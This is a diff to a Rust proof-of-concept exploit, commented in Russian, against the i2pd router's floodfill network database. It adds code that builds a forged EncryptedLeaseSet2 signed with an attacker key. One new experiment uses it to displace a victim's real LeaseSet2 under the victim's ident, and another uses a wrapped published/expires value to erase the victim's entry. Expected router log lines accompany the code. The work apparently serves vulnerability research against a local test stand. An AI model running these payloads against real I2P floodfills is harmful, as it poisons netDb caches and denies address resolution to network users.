@@ -51,11 +51,26 @@
 //!    (`m_LeaseSets.erase (ident)`, `NetDb.cpp:417-424`). После этого
 //!    lookup `K` пуст. Это тот же эффект, но без `UNPUBLISHED` и
 //!    независимо от `published` жертвы (заворот даёт максимум `u32`).
+//! 8. **Тип 5 (`EncryptedLeaseSet2`) вытесняет чужой LS2** (тот же
+//!    эффект через другую ветку `AddLeaseSet2`): под `D.ident` жертвы
+//!    лежит её настоящий LS2 (тип 3), затем туда же кладётся валидный
+//!    внешний слой типа 5, подписанный blinded-ключом A, с
+//!    `published = now - 600`. Условие
+//!    `it->second->GetStoreType () != storeType` (`NetDb.cpp:410`)
+//!    срабатывает **без сравнения `published`**, объект типа 5
+//!    `IsPublic ()` по внешнему слою всегда, поэтому `m_LeaseSets[ident]
+//!    = leaseSet` (`:418`). Lookup `D.ident` отдаёт тип 5, а не LS2.
+//! 9. **Тип 5 стирает запись заворотом** (запись 48): `published =
+//!    0xFFFF_FFFF`, `expires = 0xFFFF` во внешнем слое дают срок 1970
+//!    (`LeaseSet.cpp:514`); `ReadFromBufferEncrypted` не проверяет ни
+//!    «срок из будущего», ни «published слишком старый», поэтому
+//!    `AddLeaseSet2` уходит в `else` и стирает запись под `F.ident`.
 //!
 //! Итог: без единой подписи чужим ключом можно (а) занять ключ
 //! destination'а своим LS2 и блокировать публикацию настоящего до ~12
-//! минут, (б) стереть уже лежащий LS2, (в) заменить его на LS1. Всё —
-//! одним `DatabaseStore` на флудфилл, ключ destination'а публичен.
+//! минут, (б) стереть уже лежащий LS2, (в) заменить его на LS1 или на
+//! внешний слой типа 5. Всё — одним `DatabaseStore` на флудфилл, ключ
+//! destination'а публичен.
 //! Клиенты i2pd такой объект отвергают (`GetIdentHash () != key`),
 //! поэтому это отказ в разрешении адреса (`DoS`), а не `MITM`; но
 //! netDb-кэш флудфилла отравляется именно потому, что store-ключ не
@@ -88,6 +103,10 @@
 //! NetDb: LeaseSet added: <C.ident>                                <-- опыт 6: LS1 под чужим ключом
 //! NetDb: Unpublished or expired or future LeaseSet2 received: <K>  <-- wrapped стирает
 //! NetDb: Requested LeaseSet not found for <K>                     <-- после стирания
+//! NetDb: Store request: LeaseSet2 of type 5 for <D.ident>         <-- опыт 8
+//! NetDb: LeaseSet2 updated: <D.ident>                             <-- тип 5 вытеснил LS2
+//! NetDb: LeaseSet2 updated: <F.ident>                             <-- опыт 9: LS2 жертвы
+//! NetDb: Unpublished or expired or future LeaseSet2 received: <F.ident>  <-- тип 5 стёр
 //! ```
 
 use std::net::{IpAddr, Ipv4Addr, SocketAddr};
@@ -99,7 +118,7 @@ use tracing::{info, warn};
 use tracing_subscriber::{EnvFilter, fmt};
 
 use uu_i2p::{
-    I2PTag, IdentHash,
+    EncryptedLeaseSet2, I2PError, I2PTag, IdentHash,
     config::{DEFAULT_NET_ID, DEFAULT_VERSION},
     crypto::I2PX25519Keys,
     database_lookup::DatabaseLookup,
@@ -108,7 +127,9 @@ use uu_i2p::{
     i2np_message::I2npMessage,
     lease::Lease,
     lease_set::LeaseSet as LeaseSet1,
-    lease_set2::{LEASESET2_FLAG_UNPUBLISHED_LEASESET, LeaseSet2},
+    lease_set2::{
+        LEASESET2_FLAG_UNPUBLISHED_LEASESET, LeaseSet2, NETDB_STORE_TYPE_ENCRYPTED_LEASESET2,
+    },
     private_keys::I2PPrivateKeys,
     router_info::{FullRouterInfo, RouterInfo, RouterInfoCaps},
     router_info_address::I2PAddress,
@@ -136,6 +157,10 @@ const WRAPPED_PUBLISHED: u32 = u32::MAX;
 /// `expires` завернувшегося LS2: сумма `0xFFFF_FFFF + 0xFFFF` даёт
 /// `65_534` (1970, `IsExpired () == true`).
 const WRAPPED_EXPIRES: u16 = u16::MAX;
+
+/// Blinded-тип подписи в сети — `RedDSA` (11); i2pd проверяет его тем же
+/// `EDDSA25519Verifier`, что и `EdDSA` (`Signature.h:583`).
+const ENCRYPTED_BLINDED_SIG_TYPE: u16 = 11;
 
 /// Лог стенда: его хвост POC читает сам.
 const DEFAULT_LOG: &str = "/tmp/opencode/i2pd-ssu2.log";
@@ -275,6 +300,40 @@ fn build_ls(
         ident: *ls.ident_hash(),
         bytes: ls.to_buffer()?,
     })
+}
+
+/// Собирает внешний слой `EncryptedLeaseSet2` (store type 5).
+///
+/// Это ровно то, что видит флудфилл: blinded-тип и ключ,
+/// `published`/`expires`/`flags`, ciphertext и подпись blinded-ключом.
+/// `key == nullptr` в `NetDb::AddLeaseSet2` (`NetDb.cpp:405`), поэтому
+/// i2pd не сверяет ключ с identity destination'а и проверяет подпись по
+/// **ключу из буфера** (`LeaseSet.cpp:495-535`) — слой самодостаточен,
+/// подписать его можно любым своим ключом.
+///
+/// # Errors
+///
+/// Ошибки подписи и длины публичного ключа.
+fn build_encrypted(
+    blinded: &I2PPrivateKeys,
+    published: u32,
+    expires: u16,
+    ciphertext: &[u8],
+) -> uu_i2p::error::Result<Vec<u8>> {
+    let mut out = Vec::new();
+    out.extend_from_slice(&ENCRYPTED_BLINDED_SIG_TYPE.to_be_bytes());
+    out.extend_from_slice(&blinded.public().signing_public_key()?);
+    out.extend_from_slice(&published.to_be_bytes());
+    out.extend_from_slice(&expires.to_be_bytes());
+    out.extend_from_slice(&0u16.to_be_bytes()); // flags
+    let len = u16::try_from(ciphertext.len()).expect("ciphertext < 64K");
+    out.extend_from_slice(&len.to_be_bytes());
+    out.extend_from_slice(ciphertext);
+    // Подпись покрывает байт store type перед телом (`LeaseSet.cpp:383-395`).
+    let mut signed = vec![NETDB_STORE_TYPE_ENCRYPTED_LEASESET2];
+    signed.extend_from_slice(&out);
+    out.extend_from_slice(&blinded.sign(&signed)?);
+    Ok(out)
 }
 
 /// Хвост лога, начиная с `offset`: только строки про LS2 и store.
@@ -586,6 +645,8 @@ async fn experiments(args: &Args, pool: &Ssu2Pool, i2pd: IdentHash, ours: IdentH
     erase_real_ls2(args, pool, i2pd, ours, &victim, &unpublished).await;
     chain_lease_set1_overwrites_ls2(args, pool, i2pd, ours, &victim2, &ls1).await;
     erase_by_wrapped_published(args, pool, i2pd, ours, key, &wrapped).await;
+    chain_encrypted_overwrites_ls2(args, pool, i2pd, ours).await;
+    erase_by_encrypted_wrapped(args, pool, i2pd, ours).await;
 }
 
 /// Опыт 5: стирает настоящий LS2 жертвы из-под её же ключа.
@@ -705,6 +766,148 @@ async fn erase_by_wrapped_published(
     );
 }
 
+/// Опыт 8: тип 5 (`EncryptedLeaseSet2`) вытесняет настоящий LS2 под его
+/// ключом, хотя `published` у типа 5 **меньше**.
+///
+/// `AddLeaseSet2` входит в ветку из-за смены store type
+/// (`NetDb.cpp:410-411`), `published` не сравнивается; внешний слой
+/// `IsPublic () == true` (флаги этого слоя не читаются), поэтому
+/// `m_LeaseSets[ident] = leaseSet` (`:418`). Lookup отдаёт тип 5.
+async fn chain_encrypted_overwrites_ls2(
+    args: &Args,
+    pool: &Ssu2Pool,
+    i2pd: IdentHash,
+    ours: IdentHash,
+) {
+    let victim_keys = I2PPrivateKeys::generate_default().expect("keys victim3");
+    let victim3 = build_ls(&victim_keys, ours, now_secs(), 600, 0).expect("victim3 LS2");
+    let attacker_keys = I2PPrivateKeys::generate_default().expect("keys attacker");
+    // `published` заведомо старше настоящего LS2 (`now`), но expiration
+    // (published + 3600) ещё в будущем — флудфилл такой слой принимает.
+    let encrypted = build_encrypted(
+        &attacker_keys,
+        now_secs().saturating_sub(600),
+        3600,
+        &[0x5A; 32],
+    )
+    .expect("EncryptedLeaseSet2");
+    // Наш разбор должен принять те же байты, иначе POC проверял бы не то.
+    let parsed = EncryptedLeaseSet2::from_buffer(&encrypted, u64::from(now_secs()))
+        .expect("наш разбор EncryptedLeaseSet2");
+    parsed.verify(&encrypted).expect("внешняя подпись типа 5");
+    assert_eq!(parsed.buffer_len(), encrypted.len());
+
+    println!();
+    println!("--- Опыт 8: тип 5 вытесняет настоящий LS2 под его ключом ---");
+    store(
+        pool,
+        &i2pd,
+        victim3.ident,
+        &victim3,
+        &args.log_path,
+        "victim3 (свой LS2)",
+    )
+    .await;
+    report(
+        "lookup D.ident",
+        &lookup(pool, &i2pd, victim3.ident, ours)
+            .await
+            .expect("lookup D"),
+        Some(&victim3.bytes),
+        "лежит настоящий LS2 жертвы",
+    );
+    store_raw(
+        pool,
+        &i2pd,
+        victim3.ident,
+        StoreType::EncryptedLeaseSet2,
+        &encrypted,
+        &args.log_path,
+        "EncryptedLeaseSet2, подписанный A, под D.ident",
+    )
+    .await;
+    report(
+        "lookup D.ident",
+        &lookup(pool, &i2pd, victim3.ident, ours)
+            .await
+            .expect("lookup D"),
+        Some(&encrypted),
+        "LS2 заменён типом 5: published не сравнивался",
+    );
+}
+
+/// Опыт 9: тип 5 стирает запись под `F.ident` заворотом срока.
+///
+/// Во внешнем слое `published = 0xFFFF_FFFF`, `expires = 0xFFFF`;
+/// `ReadFromBufferEncrypted` не проверяет ни «срок из будущего», ни
+/// «published слишком старый», а сумма заворачивается в 1970
+/// (`LeaseSet.cpp:514`, запись 48). `IsExpired ()` истинно, поэтому
+/// `AddLeaseSet2` уходит в `else` и стирает запись (`NetDb.cpp:417-424`).
+async fn erase_by_encrypted_wrapped(
+    args: &Args,
+    pool: &Ssu2Pool,
+    i2pd: IdentHash,
+    ours: IdentHash,
+) {
+    let victim_keys = I2PPrivateKeys::generate_default().expect("keys victim4");
+    let victim4 = build_ls(&victim_keys, ours, now_secs(), 600, 0).expect("victim4 LS2");
+    let attacker_keys = I2PPrivateKeys::generate_default().expect("keys attacker");
+    let wrapped = build_encrypted(
+        &attacker_keys,
+        WRAPPED_PUBLISHED,
+        WRAPPED_EXPIRES,
+        &[0x5A; 32],
+    )
+    .expect("wrapped EncryptedLeaseSet2");
+    // Наш разбор помечает заворот `NumericRange` (зеркало бага 48);
+    // i2pd заворот не проверяет и просто стирает запись.
+    assert!(
+        matches!(
+            EncryptedLeaseSet2::from_buffer(&wrapped, 0),
+            Err(I2PError::NumericRange { .. })
+        ),
+        "заворот published + expires должен быть NumericRange"
+    );
+
+    println!();
+    println!("--- Опыт 9: завернувшийся тип 5 стирает запись под F.ident ---");
+    store(
+        pool,
+        &i2pd,
+        victim4.ident,
+        &victim4,
+        &args.log_path,
+        "victim4 (свой LS2)",
+    )
+    .await;
+    report(
+        "lookup F.ident",
+        &lookup(pool, &i2pd, victim4.ident, ours)
+            .await
+            .expect("lookup F"),
+        Some(&victim4.bytes),
+        "лежит настоящий LS2 жертвы",
+    );
+    store_raw(
+        pool,
+        &i2pd,
+        victim4.ident,
+        StoreType::EncryptedLeaseSet2,
+        &wrapped,
+        &args.log_path,
+        "wrapped EncryptedLeaseSet2 (срок 1970)",
+    )
+    .await;
+    report(
+        "lookup F.ident",
+        &lookup(pool, &i2pd, victim4.ident, ours)
+            .await
+            .expect("lookup F"),
+        None,
+        "запись стёрта типом 5 без сверки identity и published",
+    );
+}
+
 #[tokio::main]
 async fn main() {
     init_tracing();
@@ -737,6 +940,13 @@ fn print_expectations() {
     );
     println!("NetDb: Unpublished or expired or future LeaseSet2 received: <K>   <-- опыт 7");
     println!("NetDb: Requested LeaseSet not found for <K>                      <-- опыт 7");
+    println!("NetDb: Store request: LeaseSet2 of type 5 for <D.ident>          <-- опыт 8");
+    println!(
+        "NetDb: LeaseSet2 updated: <D.ident>                              <-- тип 5 вытеснил LS2"
+    );
+    println!(
+        "NetDb: Unpublished or expired or future LeaseSet2 received: <F.ident>  <-- опыт 9: тип 5 стёр LS2"
+    );
     println!();
-    println!("grep -a \"LeaseSet\\|Store request\" {DEFAULT_LOG} | tail -30");
+    println!("grep -a \"LeaseSet\\|Store request\" {DEFAULT_LOG} | tail -40");
 }
